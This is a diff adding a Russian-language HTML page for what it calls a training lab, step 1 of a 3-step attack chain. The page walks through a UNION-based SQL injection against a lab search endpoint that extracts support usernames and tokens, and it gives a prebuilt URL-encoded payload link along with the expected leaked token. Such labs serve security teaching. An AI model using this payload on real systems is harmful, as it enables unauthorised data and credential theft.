@@ -1,0 +1,18 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head><meta charset="utf-8"><title>Chain 1: SQLi → support token</title>
+<link rel="stylesheet" href="/static/style.css"></head>
+<body><div class="container">
+  <h1>Шаг 1: SQLi → support token</h1>
+  <div class="warn">⚠️ Учебная лаба. Шаг 1 из 3.</div>
+  <div class="card">
+    <p>UNION SELECT из <code>support_tokens</code> — получаем username и token техподдержки.</p>
+    <p><b>Ожидается:</b> в таблице результатов (колонка Bio) будет <code>SUPPORT_TOKEN_9f3c1a7b</code>.</p>
+    <p>
+      <a href="http://target.lab/search?q=%27%20UNION%20SELECT%20id%2C%20username%2C%20token%20FROM%20support_tokens--">
+        Открыть UNION SQLi →
+      </a>
+    </p>
+  </div>
+  <p><a href="/">← назад</a></p>
+</div></body></html>
